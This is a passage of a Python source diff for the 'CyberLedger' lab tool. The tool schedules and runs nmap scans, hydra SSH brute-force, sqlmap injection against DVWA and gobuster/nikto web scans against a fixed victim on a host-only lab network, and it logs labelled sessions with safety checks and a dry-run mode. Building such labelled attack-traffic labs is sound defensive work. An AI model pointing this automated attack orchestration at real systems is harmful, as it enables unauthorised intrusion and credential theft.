+    work_dir: Path,
+    *,
+    dvwa_cookie: str | None = None,
+    dry_run: bool = False,
+    which: Callable[[str], str | None] | None = None,
+) -> CommandPlan:
+    if label not in LABELS:
+        raise CommandError(f"unknown attack label: {label}")
+    if label == "port_scan":
+        return CommandPlan(
+            label=label,
+            argv=build_port_scan_argv(rng, can_syn_scan=_running_as_root()),
+        )
+    if label == "brute_force":
+        return build_brute_force_plan(cfg, rng, work_dir, dry_run=dry_run)
+    if label == "slow_brute_force":
+        return build_slow_brute_force_plan(cfg, rng, work_dir, dry_run=dry_run)
+    if label == "sql_injection":
+        cookie = dvwa_cookie
+        if cookie is None:
+            if not dry_run:
+                raise CommandError(
+                    "sql_injection needs a DVWA session cookie from dvwa_login()"
+                )
+            cookie = "PHPSESSID=<session>"
+        return CommandPlan(
+            label=label,
+            argv=build_sql_injection_argv(cfg, rng, cookie, work_dir),
+        )
+    return CommandPlan(
+        label=label,
+        argv=build_web_scan_argv(cfg, rng, which=which, dry_run=dry_run),
+    )
+
+
+def validate_environment(
+    cfg: Config, *, which: Callable[[str], str | None] | None = None
+) -> list[str]:
+    lookup = which or shutil.which
+    problems: list[str] = []
+    for tool in ("nmap", "hydra", "sqlmap"):
+        if lookup(tool) is None:
+            problems.append(f"required tool not found on PATH: {tool}")
+    gobuster = lookup("gobuster")
+    nikto = lookup("nikto")
+    if gobuster is None and nikto is None:
+        problems.append(
+            "web scanner not found on PATH: install gobuster or nikto"
+        )
+
+    def check_wordlist(path: Path, name: str) -> None:
+        if not path.is_file():
+            problems.append(f"wordlist not found ({name}): {path}")
+        elif not os.access(path, os.R_OK):
+            problems.append(f"wordlist not readable ({name}): {path}")
+        elif path.stat().st_size == 0:
+            problems.append(f"wordlist is empty ({name}): {path}")
+
+    check_wordlist(cfg.ssh.wordlist, "ssh.wordlist")
+    if gobuster is not None:
+        check_wordlist(cfg.web.gobuster_wordlist, "web.gobuster_wordlist")
+    return problems
+
+
+def parse_hydra_success(output: str) -> tuple[str, str] | None:
+    match = HYDRA_SUCCESS_RE.search(output)
+    if not match:
+        return None
+    return match.group(1), match.group(2)
+
+
+# ---------------------------------------------------------------------------
+# Scheduler
+# ---------------------------------------------------------------------------
+
+
+@dataclass(frozen=True)
+class NextSession:
+    label: str
+    start_at: datetime
+    infeasible: bool = False
+
+
+def _empty_state() -> dict[str, Any]:
+    return {
+        "version": STATE_VERSION,
+        "days": {},
+        "last_end_epoch": None,
+        "last_end": None,
+        "sessions_recorded": 0,
+    }
+
+
+def load_state(path: Path | str) -> dict[str, Any]:
+    path = Path(path)
+    if not path.exists():
+        return _empty_state()
+    try:
+        state = json.loads(path.read_text(encoding="utf-8"))
+    except (OSError, json.JSONDecodeError) as exc:
+        raise StateError(f"cannot read state file {path}: {exc}") from exc
+    if not isinstance(state, dict) or state.get("version") != STATE_VERSION:
+        raise StateError(f"unsupported state file version in {path}")
+    if not isinstance(state.get("days"), dict):
+        raise StateError(f"invalid days map in state file {path}")
+    return state
+
+
+def save_state(path: Path | str, state: dict[str, Any]) -> None:
+    path = Path(path)
+    path.parent.mkdir(parents=True, exist_ok=True)
+    tmp = path.with_name(path.name + ".tmp")
+    with tmp.open("w", encoding="utf-8") as handle:
+        json.dump(state, handle, indent=2, sort_keys=True)
+        handle.write("\n")
+        handle.flush()
+        os.fsync(handle.fileno())
+    os.replace(tmp, path)
+    try:
+        dir_fd = os.open(path.parent, os.O_RDONLY)
+    except OSError:
+        return
+    try:
+        os.fsync(dir_fd)
+    except OSError:
+        pass
+    finally:
+        os.close(dir_fd)
+
+
+def record_session(
+    state: dict[str, Any], label: str, start: datetime, end: datetime
+) -> None:
+    days = state.setdefault("days", {})
+    day_key = start.date().isoformat()
+    counts = days.setdefault(day_key, {})
+    counts[label] = counts.get(label, 0) + 1
+    state["last_end_epoch"] = end.timestamp()
+    state["last_end"] = end.astimezone().isoformat(timespec="seconds")
+    state["sessions_recorded"] = int(state.get("sessions_recorded", 0)) + 1
+    if len(days) > 14:
+        for old_key in sorted(days)[:-14]:
+            del days[old_key]
+
+
+class LabScheduler:
+    """Chooses the next label, start time and gap from persisted state."""
+
+    def __init__(self, cfg: Config, state: dict[str, Any], rng: random.Random):
+        self.cfg = cfg
+        self.state = state
+        self.rng = rng
+
+    def counts_for(self, day: date) -> dict[str, int]:
+        return dict(self.state.get("days", {}).get(day.isoformat(), {}))
+
+    def remaining_labels(self, day: date) -> list[str]:
+        counts = self.counts_for(day)
+        remaining: list[str] = []
+        for label in LABELS:
+            needed = (
+                self.cfg.schedule.sessions_per_label_per_day - counts.get(label, 0)
+            )
+            remaining.extend([label] * max(0, needed))
+        return remaining
+
+    def last_end(self) -> datetime | None:
+        epoch = self.state.get("last_end_epoch")
+        if epoch is None:
+            return None
+        return datetime.fromtimestamp(float(epoch))
+
+    def next_session(self, now: datetime) -> NextSession | None:
+        day = now.date()
+        remaining = self.remaining_labels(day)
+        if not remaining:
+            return None
+        label = self.rng.choice(remaining)
+        sched = self.cfg.schedule
+        min_gap = timedelta(seconds=sched.min_gap_seconds)
+        max_gap = timedelta(seconds=sched.max_gap_seconds)
+        midnight = datetime.combine(day + timedelta(days=1), dt_time.min)
+        total_needed = timedelta(
+            seconds=sum(
+                self.cfg.estimated_durations_seconds[item] for item in remaining
+            )
+            + (len(remaining) - 1) * sched.min_gap_seconds
+        )
+        last_end = self.last_end()
+        if last_end is None:
+            jitter = timedelta(
+                seconds=self.rng.uniform(0, sched.start_jitter_seconds)
+            )
+            start_at = now + jitter
+            infeasible = start_at + total_needed > midnight
+            if infeasible:
+                start_at = now
+            return NextSession(label=label, start_at=start_at, infeasible=infeasible)
+
+        earliest = max(now, last_end + min_gap)
+        if earliest + total_needed > midnight:
+            return NextSession(label=label, start_at=earliest, infeasible=True)
+        latest_start = midnight - total_needed
+        allowed_gap = (latest_start - last_end).total_seconds()
+        effective_max = max(
+            float(sched.min_gap_seconds),
+            min(float(sched.max_gap_seconds), allowed_gap),
+        )
+        if effective_max > sched.min_gap_seconds:
+            gap_seconds = self.rng.uniform(
+                float(sched.min_gap_seconds), effective_max
+            )
+        else:
+            gap_seconds = float(sched.min_gap_seconds)
+        start_at = last_end + timedelta(seconds=gap_seconds)
+        if start_at < now:
+            start_at = now
+        return NextSession(label=label, start_at=start_at, infeasible=False)
+
+
+# ---------------------------------------------------------------------------
+# notes.csv, sessions.jsonl, state persistence
+# ---------------------------------------------------------------------------
+
+
+def format_csv_time(value: datetime) -> str:
+    return value.strftime(CSV_TIME_FORMAT)
+
+
+def format_json_time(value: datetime) -> str:
+    return value.astimezone().isoformat(timespec="seconds")
+
+
+def append_csv_row(
+    path: Path | str,
+    *,
+    start: datetime,
+    end: datetime,
+    from_ip: str,
+    label: str,
+    tool_and_command: str,
+    notes: str,
+) -> None:
+    path = Path(path)
+    path.parent.mkdir(parents=True, exist_ok=True)
+    needs_header = not path.exists() or path.stat().st_size == 0
+    with path.open("a", encoding="utf-8", newline="") as handle:
+        writer = csv.writer(handle)
+        if needs_header:
+            writer.writerow(CSV_HEADER)
+        writer.writerow(
+            [
+                format_csv_time(start),
+                format_csv_time(end),
+                from_ip,
+                label,
+                tool_and_command,
+                notes,
+            ]
+        )
+        handle.flush()
+        os.fsync(handle.fileno())
+
+
+def append_jsonl(path: Path | str, record: dict[str, Any]) -> None:
+    path = Path(path)
+    path.parent.mkdir(parents=True, exist_ok=True)
+    line = json.dumps(record, sort_keys=True, separators=(",", ":")) + "\n"
+    with path.open("a", encoding="utf-8") as handle:
+        handle.write(line)
+        handle.flush()
+        os.fsync(handle.fileno())
+
+
+# ---------------------------------------------------------------------------
+# Session execution
+# ---------------------------------------------------------------------------
+
+
+@dataclass(frozen=True)
+class ChildResult:
+    exit_code: int | None
+    status: str  # completed | timeout | stopped | error
+    error: str | None
+    end: datetime
+    log_path: Path
+
+
+def build_notes(
+    label: str,
+    *,
+    status: str,
+    exit_code: int | None,
+    error: str | None = None,
+    output_text: str = "",
+    extra: dict[str, Any] | None = None,
+    timeout_seconds: int | None = None,
+) -> str:
+    parts: list[str] = []
+    if status == "stopped":
+        parts.append("stopped early")
+    if status == "timeout":
+        if timeout_seconds is not None:
+            parts.append(f"timeout after {timeout_seconds}s (killed)")
+        else:
+            parts.append("timeout (killed)")
+    if status == "error" and error:
+        parts.append(f"error: {error}")
+    if exit_code is not None:
+        parts.append(f"exit code {exit_code}")
+    if label in ("brute_force", "slow_brute_force") and status in (
+        "completed",
+        "timeout",
+        "stopped",
+    ):
+        found = parse_hydra_success(output_text)
+        if found:
+            parts.append(f"password found: {found[0]}")
+        else:
+            parts.append("no password found")
+            if (
+                label == "brute_force"
+                and extra
+                and extra.get("include_valid_password")
+            ):
+                parts.append("expected test password was not reached")
+    if not parts:
+        parts.append("completed")
+    return "; ".join(parts)
+
+
+def terminate_process(proc: Any, *, grace: float = 5.0) -> None:
+    try:
+        proc.terminate()
+    except ProcessLookupError:
+        return
+    try:
+        proc.wait(timeout=grace)
+        return
+    except subprocess.TimeoutExpired:
+        pass
+    try:
+        proc.kill()
+    except ProcessLookupError:
+        return
+    try:
+        proc.wait(timeout=grace)
+    except subprocess.TimeoutExpired:
+        pass
+
+
+class LabRunner:
+    def __init__(
+        self,
+        cfg: Config,
+        state: dict[str, Any],
+        rng: random.Random,
+        *,
+        clock: Callable[[], datetime] | None = None,
+        monotonic: Callable[[], float] | None = None,
+        stop_event: threading.Event | None = None,
+        popen: Callable[..., Any] | None = None,
+        safety_checker: Callable[[], SafetyReport] | None = None,
+        which: Callable[[str], str | None] | None = None,
+        log: Callable[[str], None] | None = None,
+    ):
+        self.cfg = cfg
+        self.state = state
+        self.rng = rng
+        self.clock = clock or datetime.now
+        self.monotonic = monotonic or time.monotonic
+        self.stop_event = stop_event or threading.Event()
+        self.popen = popen or subprocess.Popen
+        self.safety_checker = safety_checker or (lambda: check_safety())
+        self.which = which or shutil.which
+        self.log = log or (lambda message: print(message, file=sys.stderr))
+        self.scheduler = LabScheduler(cfg, state, rng)
+
+    def _wait_until(
+        self, target: datetime, end_time: datetime | None = None
+    ) -> bool:
+        while True:
+            if self.stop_event.is_set():
+                return False
+            now = self.clock()
+            if end_time is not None and now >= end_time:
+                return True
+            remaining = (target - now).total_seconds()
+            if remaining <= 0:
+                return True
+            self.stop_event.wait(min(remaining, 0.5))
+
+    def _execute_plan(
+        self, plan: CommandPlan, work_dir: Path
+    ) -> tuple[ChildResult, str]:
+        log_path = work_dir / f"{plan.label}.log"
+        timeout_seconds = self.cfg.timeouts_seconds[plan.label]
+        with log_path.open("wb") as log_handle:
+            header = (
+                f"# label={plan.label} started={format_json_time(self.clock())} "
+                f"argv={shlex.join(plan.argv)}\n"
+            )
+            log_handle.write(header.encode("utf-8"))
+            log_handle.flush()
+            try:
+                proc = self.popen(
+                    plan.argv,
+                    shell=False,
+                    stdin=subprocess.DEVNULL,
+                    stdout=log_handle,
+                    stderr=subprocess.STDOUT,
+                    start_new_session=True,
+                    cwd=str(work_dir),
+                )
+            except OSError as exc:
+                return (
+                    ChildResult(
+                        exit_code=None,
+                        status="error",
+                        error=str(exc),
+                        end=self.clock(),
+                        log_path=log_path,
+                    ),
+                    "",
+                )
+            deadline = self.monotonic() + timeout_seconds
+            status = "completed"
+            while proc.poll() is None:
+                if self.stop_event.is_set():
+                    status = "stopped"
+                    terminate_process(proc)
+                    break
+                if self.monotonic() >= deadline:
+                    status = "timeout"
+                    terminate_process(proc)
+                    break
+                self.stop_event.wait(0.2)
+            exit_code = proc.wait()
+        output_text = log_path.read_text(encoding="utf-8", errors="replace")
+        return (
+            ChildResult(
+                exit_code=exit_code,
+                status=status,
+                error=None,
+                end=self.clock(),
+                log_path=log_path,
+            ),
+            output_text,
+        )
+
+    def _finalize(
+        self,
+        *,
+        label: str,
+        start: datetime,
+        end: datetime,
+        argv: list[str],
+        exit_code: int | None,
+        status: str,
+        notes: str,
+        log_path: Path | None,
+        extra: dict[str, Any],
+        from_ip: str,
+    ) -> dict[str, Any]:
+        tool_and_command = shlex.join(argv)
+        append_csv_row(
+            self.cfg.output.notes_csv,
+            start=start,
+            end=end,
+            from_ip=from_ip,
+            label=label,
+            tool_and_command=tool_and_command,
+            notes=notes,
+        )
+        record = {
+            "label": label,
+            "start": format_json_time(start),
+            "end": format_json_time(end),
+            "start_epoch": round(start.timestamp(), 3),
+            "end_epoch": round(end.timestamp(), 3),
+            "duration_seconds": round((end - start).total_seconds(), 3),
+            "from_ip": from_ip,
+            "target_ip": TARGET_IP,
+            "argv": list(argv),
+            "exit_code": exit_code,
+            "status": status,
+            "timed_out": status == "timeout",
+            "stopped": status == "stopped",
+            "notes": notes,
+            "log_file": str(log_path) if log_path is not None else None,
+            "extra": extra,
+        }
+        append_jsonl(self.cfg.output.jsonl_log, record)
+        record_session(self.state, label, start, end)
+        save_state(self.cfg.output.state_file, self.state)
+        return record
+
+    def _run_session(self, label: str, report: SafetyReport) -> dict[str, Any]:
+        start = self.clock()
+        work_dir = self.cfg.output.session_log_dir / (
+            f"{start:%Y%m%d-%H%M%S}-{label}"
+        )
+        plan: CommandPlan | None = None
+        try:
+            cookie = (
+                dvwa_login(self.cfg.dvwa) if label == "sql_injection" else None
+            )
+            plan = build_command_plan(
+                label,
+                self.cfg,
+                self.rng,
+                work_dir,
+                dvwa_cookie=cookie,
+                which=self.which,
+            )
+            work_dir.mkdir(parents=True, exist_ok=True)
+            for file_path, content in plan.files.items():
+                file_path.parent.mkdir(parents=True, exist_ok=True)
+                file_path.write_text(content, encoding="utf-8")
+        except Exception as exc:  # preparation failure still gets an honest row
+            end = self.clock()
+            notes = build_notes(
+                label, status="error", exit_code=None, error=str(exc)
+            )
+            return self._finalize(
+                label=label,
+                start=start,
+                end=end,
+                argv=plan.argv if plan is not None else [],
+                exit_code=None,
+                status="error",
+                notes=notes,
+                log_path=None,
+                extra=plan.extra if plan is not None else {},
+                from_ip=report.attacker_ip,
+            )
+
+        result, output_text = self._execute_plan(plan, work_dir)
+        notes = build_notes(
+            label,
+            status=result.status,
+            exit_code=result.exit_code,
+            error=result.error,
+            output_text=output_text,
+            extra=plan.extra,
+            timeout_seconds=self.cfg.timeouts_seconds[label],
+        )
+        return self._finalize(
+            label=label,
+            start=start,
+            end=result.end,
+            argv=plan.argv,
+            exit_code=result.exit_code,
+            status=result.status,
+            notes=notes,
+            log_path=result.log_path,
+            extra=plan.extra,
+            from_ip=report.attacker_ip,
+        )
+
+    def run_once(self, label: str) -> dict[str, Any]:
+        report = self.safety_checker()
+        return self._run_session(label, report)
+
+    def run(self, end_time: datetime | None = None) -> int:
+        if self.stop_event.is_set():
+            return 130
+        if end_time is not None and self.clock() >= end_time:
+            return 0
+        try:
+            self.safety_checker()
+        except SafetyError as exc:
+            print(f"error: safety check failed: {exc}", file=sys.stderr)
+            return 1
+        while not self.stop_event.is_set():
+            now = self.clock()
+            if end_time is not None and now >= end_time:
+                return 0
+            nxt = self.scheduler.next_session(now)
+            if nxt is None:
+                next_midnight = datetime.combine(
+                    now.date() + timedelta(days=1), dt_time.min
+                )
+                wake = (
+                    min(next_midnight, end_time)
+                    if end_time is not None
+                    else next_midnight
+                )
+                if not self._wait_until(wake, end_time):
+                    break
+                continue
+            if nxt.infeasible:
+                self.log(
+                    f"warning: not enough time left today to fit every remaining "
+                    f"session before midnight; next {nxt.label} at "
+                    f"{format_csv_time(nxt.start_at)}"
+                )
+            if end_time is not None and nxt.start_at >= end_time:
+                return 0
+            if not self._wait_until(nxt.start_at, end_time):
+                break
+            if self.stop_event.is_set():
+                break
+            now = self.clock()
+            if end_time is not None and now >= end_time:
+                return 0
+            if now.date() != nxt.start_at.date():
+                continue
+            try:
+                report = self.safety_checker()
+            except SafetyError as exc:
+                # Mid-run (e.g. the victim VM is rebooting): skip this slot and
+                # retry later instead of ending a multi-day unattended run.
+                # Nothing is executed and no notes row is written.
+                retry_at = now + timedelta(seconds=SAFETY_RETRY_SECONDS)
+                self.log(
+                    f"warning: safety check failed, nothing was run: {exc}; "
+                    f"retrying at {format_csv_time(retry_at)}"
+                )
+                if not self._wait_until(retry_at, end_time):
+                    break
+                continue
+            if self.stop_event.is_set():
+                break
+            self._run_session(nxt.label, report)
+        return 130 if self.stop_event.is_set() else 0
+
+
+# ---------------------------------------------------------------------------
+# dry run
+# ---------------------------------------------------------------------------
+
+
+def dry_run(
+    cfg: Config,
+    rng: random.Random,
+    *,
+    now: datetime | None = None,
+    print_fn: Callable[[str], None] | None = None,
+) -> int:
+    printer = print_fn or print
+    start_now = now or datetime.now()
+    end = cfg.schedule.end_time
+    if end is None:
+        end = start_now + timedelta(days=3)
+    if end <= start_now:
+        printer("dry run: end_time is already in the past; nothing to schedule")
+        return 0
+    state = copy.deepcopy(load_state(cfg.output.state_file))
+    scheduler = LabScheduler(cfg, state, rng)
+    current = start_now
+    count = 0
+    printer(f"dry run against {TARGET_IP}; nothing will be executed")
+    while count < 200 and current < end:
+        nxt = scheduler.next_session(current)
+        if nxt is None:
+            next_midnight = datetime.combine(
+                current.date() + timedelta(days=1), dt_time.min
+            )
+            current = min(next_midnight, end)
+            continue
+        if nxt.start_at >= end:
+            break
+        work_dir = Path("<run-dir>")
+        plan = build_command_plan(
+            nxt.label, cfg, rng, work_dir, dry_run=True
+        )
+        duration = timedelta(
+            seconds=cfg.estimated_durations_seconds[nxt.label]
+        )
+        end_at = nxt.start_at + duration
+        printer(
+            f"{nxt.start_at:%Y-%m-%d %H:%M:%S}  {nxt.label:<17} "
+            f"{shlex.join(plan.argv)}"
+        )
+        record_session(state, nxt.label, nxt.start_at, end_at)
+        current = end_at
+        count += 1
+    printer(f"dry run: {count} sessions planned, nothing executed")
+    return 0
+
+
+# ---------------------------------------------------------------------------
+# CLI
+# ---------------------------------------------------------------------------
+
+
+def build_parser() -> argparse.ArgumentParser:
+    parser = argparse.ArgumentParser(
+        description=(
+            "Run the CyberLedger lab attack schedule against the fixed "
+            f"victim {TARGET_IP} on the host-only lab network."
+        )
+    )
+    parser.add_argument(
+        "--config",
+        type=Path,
+        default=DEFAULT_CONFIG_PATH,
+        help=f"path to the JSON config file (default: {DEFAULT_CONFIG_PATH})",
+    )
+    mode = parser.add_mutually_exclusive_group()
+    mode.add_argument(
+        "--dry-run",
+        action="store_true",
+        help="print the planned schedule and commands without running anything",
+    )
+    mode.add_argument(
+        "--once",
+        choices=LABELS,
+        metavar="LABEL",
+        help=f"run one session of LABEL now ({', '.join(LABELS)})",
+    )
+    return parser
+
+
+def _install_signal_handlers(
+    stop_event: threading.Event,
+) -> dict[int, Any]:
+    previous: dict[int, Any] = {}
+
+    def handler(_signum: int, _frame: Any) -> None:
+        stop_event.set()
+
+    for sig in (signal.SIGINT, signal.SIGTERM):
+        try:
+            previous[sig] = signal.signal(sig, handler)
+        except ValueError:
+            # Not in the main thread (for example inside a test runner).
+            pass
+    return previous
+
+
+def _restore_signal_handlers(previous: dict[int, Any]) -> None:
+    for sig, old_handler in previous.items():
+        try:
+            signal.signal(sig, old_handler)
+        except ValueError:
+            pass
+
+
+def main(argv: Sequence[str] | None = None) -> int:
+    parser = build_parser()
+    args = parser.parse_args(argv)
+    try:
+        cfg = load_config(args.config)
+    except ConfigError as exc:
+        print(f"error: {exc}", file=sys.stderr)
+        return 2
+    rng = random.Random()
+
+    if args.dry_run:
+        try:
+            return dry_run(cfg, rng)
+        except (ConfigError, StateError, CommandError) as exc:
+            print(f"error: {exc}", file=sys.stderr)
+            return 2
+
+    problems = validate_environment(cfg)
+    if problems:
+        for problem in problems:
+            print(f"error: {problem}", file=sys.stderr)
+        print(
+            "error: install the missing tools/wordlists or update the config "
+            "before running (nothing was executed).",
+            file=sys.stderr,
+        )
+        return 1
+
+    try:
+        state = load_state(cfg.output.state_file)
+    except StateError as exc:
+        print(f"error: {exc}", file=sys.stderr)
+        return 1
+
+    stop_event = threading.Event()
+    previous_handlers = _install_signal_handlers(stop_event)
+    try:
+        runner = LabRunner(cfg, state, rng, stop_event=stop_event)
+        if args.once:
+            try:
+                record = runner.run_once(args.once)
+            except SafetyError as exc:
+                print(f"error: safety check failed: {exc}", file=sys.stderr)
+                return 1
+            except (StateError, OSError) as exc:
+                print(f"error: could not record the session: {exc}", file=sys.stderr)
+                return 1
+            print(
+                f"completed {args.once}: "
+                f"{format_csv_time(datetime.fromtimestamp(record['start_epoch']))} "
+                f"to {format_csv_time(datetime.fromtimestamp(record['end_epoch']))} "
+                f"({record['notes']})"
+            )
+            return 0
+        try:
+            return runner.run(cfg.schedule.end_time)
+        except (StateError, OSError) as exc:
+            print(f"error: could not record the session: {exc}", file=sys.stderr)
+            return 1
+    finally:
+        _restore_signal_handlers(previous_handlers)
+
+
+if __name__ == "__main__":
+    sys.exit(main())
